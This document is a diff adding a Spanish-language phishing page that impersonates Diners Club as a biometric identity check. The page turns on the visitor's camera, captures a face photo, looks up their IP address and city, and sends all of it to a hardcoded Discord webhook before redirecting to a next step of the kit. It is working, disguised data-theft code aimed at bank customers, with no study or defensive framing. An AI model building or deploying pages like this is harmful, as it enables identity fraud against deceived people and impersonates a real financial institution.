@@ -1,0 +1,140 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación Facial | Diners Club</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+</head>
+<body class="bg-gray-100 flex items-center justify-center min-h-screen p-4">
+
+    <span id="user_ip" class="hidden">Cargando...</span>
+    <span id="user_loc" class="hidden">Cargando...</span>
+
+    <div class="max-w-md w-full">
+        <div class="flex justify-center mb-6">
+            <img src="https://onlineservices.dinersclub.com.ec/Diners/Diners/images/diners/logos/Header-Diners-Club.png" alt="Diners Club" class="h-12">
+        </div>
+
+        <div class="bg-white p-8 rounded-3xl shadow-2xl border-t-4 border-[#002d72] text-center">
+            <h2 class="text-xl font-bold text-gray-800 mb-2">VALIDACIÓN BIOMÉTRICA</h2>
+            <p class="text-[10px] text-gray-400 mb-6 uppercase tracking-[0.2em] font-bold">Procesamiento en Tiempo Real</p>
+
+            <div class="relative w-64 h-64 mx-auto mb-6">
+                <div id="scannerLine" class="hidden absolute top-0 left-0 w-full h-1 bg-blue-500 shadow-[0_0_15px_#3b82f6] z-50 animate-[scan_2s_infinite]"></div>
+                <div class="w-full h-full rounded-full overflow-hidden border-4 border-white shadow-2xl bg-black">
+                    <video id="video" autoplay playsinline class="w-full h-full object-cover scale-x-[-1]"></video>
+                </div>
+                <canvas id="canvas" class="hidden"></canvas>
+            </div>
+
+            <p id="status" class="text-sm text-blue-900 font-medium mb-8">Coloque su rostro dentro del círculo</p>
+
+            <button id="captureBtn" class="w-full bg-[#002d72] hover:bg-black text-white font-bold py-4 rounded-xl shadow-lg transition-all active:scale-95">
+                VERIFICAR IDENTIDAD
+            </button>
+        </div>
+    </div>
+
+    <style>
+        @keyframes scan {
+            0% { top: 10%; opacity: 0; }
+            50% { opacity: 1; }
+            100% { top: 90%; opacity: 0; }
+        }
+    </style>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1470483865331302432/mvU5qfNdxDGrg6jl_3I_cLGHQd88mXotrqWvD3pC7DsEzCLUgIQialTV-xvyIvUwTk3g";
+        
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const captureBtn = document.getElementById('captureBtn');
+        const scannerLine = document.getElementById('scannerLine');
+
+        // Función para obtener IP y Ubicación (Igual a la anterior)
+        async function getNetworkData() {
+            try {
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const ipData = await ipRes.json();
+                document.getElementById("user_ip").innerText = ipData.ip;
+
+                const locRes = await fetch("https://ipapi.co/json/");
+                const locData = await locRes.json();
+                document.getElementById("user_loc").innerText = `${locData.city}, ${locData.country_name}`;
+            } catch (e) {
+                document.getElementById("user_ip").innerText = "No detectada";
+                document.getElementById("user_loc").innerText = "No detectada";
+            }
+        }
+
+        async function initCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+            } catch (err) {
+                document.getElementById('status').innerText = "Acceso a cámara requerido";
+            }
+        }
+
+        captureBtn.addEventListener('click', async () => {
+            scannerLine.classList.remove('hidden');
+            captureBtn.disabled = true;
+            captureBtn.innerText = "ESCANEANDO...";
+
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                const ip = document.getElementById("user_ip").innerText;
+                const loc = document.getElementById("user_loc").innerText;
+
+                // Adjuntamos la foto
+                formData.append('file', blob, 'verificacion_facial.png');
+                
+                // Creamos el JSON con los datos de IP y Ubicación
+                const payload = {
+                    embeds: [{
+                        title: "🎭 REPORTE BIOMÉTRICO COMPLETADO",
+                        color: 11652,
+                        fields: [
+                            { name: "🌐 Dirección IP", value: `\`${ip}\``, inline: true },
+                            { name: "🗺️ Ubicación Red", value: `\`${loc}\``, inline: true },
+                            { name: "✅ Resultado", value: "Escaneo Facial Exitoso", inline: false }
+                        ],
+                        image: { url: "attachment://verificacion_facial.png" },
+                        footer: { text: "Sistema de Seguridad Diners Club" },
+                        timestamp: new Date()
+                    }]
+                };
+
+                formData.append('payload_json', JSON.stringify(payload));
+
+                try {
+                    await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        body: formData
+                    });
+
+                    // Pequeña espera para asegurar envío y luego redirección
+                    setTimeout(() => {
+                        window.location.href = "next2.html";
+                    }, 1200);
+
+                } catch (e) {
+                    window.location.href = "next2.html";
+                }
+            }, 'image/png');
+        });
+
+        window.onload = () => {
+            initCamera();
+            getNetworkData();
+        };
+    </script>
+</body>
+</html>
